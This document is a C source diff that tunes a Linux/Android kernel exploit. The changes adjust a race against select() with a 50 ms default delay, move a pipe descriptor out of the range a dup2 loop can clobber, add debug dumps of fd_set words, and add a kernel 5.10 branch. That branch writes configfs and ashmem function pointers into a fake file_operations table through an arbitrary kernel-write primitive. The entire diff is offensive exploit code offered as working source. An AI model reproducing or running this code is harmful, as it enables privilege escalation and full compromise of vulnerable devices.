@@ -44,7 +44,11 @@ uint64_t slide_bootid_want;
 ssize_t slide_bootid_restore_ret = -1;
 
 static int route_delay_usec(int attempt) {
-  int default_delay = pselect_custom_write_enabled() ? 0 : -1;
+  /* Custom write modes (W1/W2) used to default to 0, which lets the consumer
+   * run sched_setattr() before select() has copied stack_fds over the waiter
+   * (the chain walk then sees the stale waiter and usually does nothing).
+   * 50 ms is after the stack_fds copy and well inside the 200 ms timeout. */
+  int default_delay = pselect_custom_write_enabled() ? 50000 : -1;
   int override = env_int_range("PSELECT_ROUTE_DELAY_USEC",
                                default_delay, -1, 1000000);
   if (override >= 0) {
@@ -228,12 +232,16 @@ void do_pselect_fake_lock_route(void) {
 
     int pipefd[2];
     SYSCHK(pipe(pipefd));
-    int block_fd = (int)syscall(SYS_timerfd_create, CLOCK_MONOTONIC, 0);
-    if (block_fd < 0) {
-      pr_warning("pselect timerfd_create failed errno=%d; using pipe read end\n",
-                 errno);
-      block_fd = pipefd[0];
+    /* 5.10: block select on the pipe read-end (timerfd made select return
+     * early with ret=4). Move the pipe write-end to a high FD so
+     * open_selected_fds' dup2 loop over FDs 0..NFDS-1 cannot clobber it
+     * (clobbering the write-end closes it → EOF → select returns at once). */
+    int pipe_w_high = fcntl(pipefd[1], F_DUPFD, PSELECT_ROUTE_NFDS + 64);
+    if (pipe_w_high >= 0) {
+      close(pipefd[1]);
+      pipefd[1] = pipe_w_high;
     }
+    int block_fd = pipefd[0];
     int high_read = fcntl(block_fd, F_DUPFD, PSELECT_ROUTE_NFDS + 16);
     if (high_read < 0) {
       cfi_last_step = 31;
@@ -285,18 +293,54 @@ void do_pselect_fake_lock_route(void) {
     };
 
     pr_info("pselect pre-select +%.0fms\n", fops_elapsed_ms(&route_t0));
+    {
+      const uint64_t *bi = (const uint64_t *)&in;
+      const uint64_t *bo = (const uint64_t *)&out;
+      const uint64_t *be = (const uint64_t *)&ex;
+      pr_info("pselect pre words in=%llx %llx %llx %llx %llx out=%llx %llx %llx %llx %llx ex=%llx %llx %llx %llx %llx\n",
+        (unsigned long long)bi[0],(unsigned long long)bi[1],(unsigned long long)bi[2],(unsigned long long)bi[3],(unsigned long long)bi[4],
+        (unsigned long long)bo[0],(unsigned long long)bo[1],(unsigned long long)bo[2],(unsigned long long)bo[3],(unsigned long long)bo[4],
+        (unsigned long long)be[0],(unsigned long long)be[1],(unsigned long long)be[2],(unsigned long long)be[3],(unsigned long long)be[4]);
+    }
     errno = 0;
     int ret = select(PSELECT_ROUTE_NFDS, &in, &out, &ex, &timeout);
     int saved_errno = errno;
     pr_info("pselect post-select +%.0fms ret=%d\n", fops_elapsed_ms(&route_t0), ret);
+    {
+      char rbuf[600];
+      int blen = 0;
+      rbuf[0] = '\0';
+      for (int fi = 0; fi < PSELECT_ROUTE_NFDS && blen < (int)sizeof(rbuf) - 8; fi++) {
+        char tag = 0;
+        if (FD_ISSET(fi, &in)) tag = 'I';
+        else if (FD_ISSET(fi, &out)) tag = 'O';
+        else if (FD_ISSET(fi, &ex)) tag = 'E';
+        if (tag) blen += snprintf(rbuf + blen, sizeof(rbuf) - blen, "%d%c ", fi, tag);
+      }
+      pr_info("pselect ready fds: [%s]\n", rbuf);
+    }
     atomic_store(&punch_consume_go, 0);
     calls = atomic_load(&consumer_calls);
     success = atomic_load(&consumer_success);
     pr_info("pselect returned attempt=%d ret=%d errno=%d calls=%d success=%d delay=%d\n",
             route_attempt, ret, saved_errno, calls, success, delay_usec);
+    {
+      const uint64_t *bi = (const uint64_t *)&in;
+      const uint64_t *bo = (const uint64_t *)&out;
+      const uint64_t *be = (const uint64_t *)&ex;
+      pr_info("pselect post words in=%llx %llx %llx %llx %llx out=%llx %llx %llx %llx %llx ex=%llx %llx %llx %llx %llx\n",
+        (unsigned long long)bi[0],(unsigned long long)bi[1],(unsigned long long)bi[2],(unsigned long long)bi[3],(unsigned long long)bi[4],
+        (unsigned long long)bo[0],(unsigned long long)bo[1],(unsigned long long)bo[2],(unsigned long long)bo[3],(unsigned long long)bo[4],
+        (unsigned long long)be[0],(unsigned long long)be[1],(unsigned long long)be[2],(unsigned long long)be[3],(unsigned long long)be[4]);
+      if (!(calls > 0 && success > 0) && getenv("PSELECT_ABORT_ON_MISS")) {
+        pr_info("pselect ABORT_ON_MISS -> exit 0\n");
+        _exit(0);
+      }
+    }
 
     int route_quality_miss = 0;
     int route_signal = calls > 0 && success > 0;
+    pselect_last_route_signal = route_signal;
     int cfi_probed = 0;
     if (route_signal) {
       cfi_probed = 1;
@@ -365,12 +409,12 @@ int repair_fake_fops_llseek(int fd) {
 }
 
 int refresh_fake_fops_text(int fd) {
+  int k510 = active_offsets && active_offsets->uname_r &&
+             strncmp(active_offsets->uname_r, "5.10.", 5) == 0;
   struct fops_slot {
     size_t off;
     uint64_t value;
   } slots[] = {
-    {FOPS_READ_ITER_OFF, text_addr(CONFIGFS_READ_ITER)},
-    {FOPS_WRITE_ITER_OFF, text_addr(CONFIGFS_BIN_WRITE_ITER)},
     {FOPS_IOCTL_OFF, text_addr(ASHMEM_IOCTL)},
     {FOPS_COMPAT_IOCTL_OFF, text_addr(ASHMEM_COMPAT_IOCTL)},
     {FOPS_MMAP_OFF, text_addr(ASHMEM_MMAP)},
@@ -379,12 +423,29 @@ int refresh_fake_fops_text(int fd) {
     {FOPS_SPLICE_READ_OFF, text_addr(COPY_SPLICE_READ)},
     {FOPS_SHOW_FDINFO_OFF, text_addr(ASHMEM_SHOW_FDINFO)},
   };
+  struct fops_slot cfg510[] = {
+    {FOPS_READ_OFF, text_addr(CONFIGFS_READ_ITER)},
+    {FOPS_WRITE_OFF, text_addr(CONFIGFS_BIN_WRITE_ITER)},
+  };
+  struct fops_slot cfgnew[] = {
+    {FOPS_READ_ITER_OFF, text_addr(CONFIGFS_READ_ITER)},
+    {FOPS_WRITE_ITER_OFF, text_addr(CONFIGFS_BIN_WRITE_ITER)},
+  };
 
   for (size_t i = 0; i < sizeof(slots) / sizeof(slots[0]); i++) {
     uintptr_t target = fake_fops + slots[i].off;
     if (kernel_write_data(fd, target, &slots[i].value,
         sizeof(slots[i].value)) !=
         (ssize_t)sizeof(slots[i].value)) {
+      return 0;
+    }
+  }
+  struct fops_slot *cfg = k510 ? cfg510 : cfgnew;
+  for (size_t i = 0; i < 2; i++) {
+    uintptr_t target = fake_fops + cfg[i].off;
+    if (kernel_write_data(fd, target, &cfg[i].value,
+        sizeof(cfg[i].value)) !=
+        (ssize_t)sizeof(cfg[i].value)) {
       return 0;
     }
   }
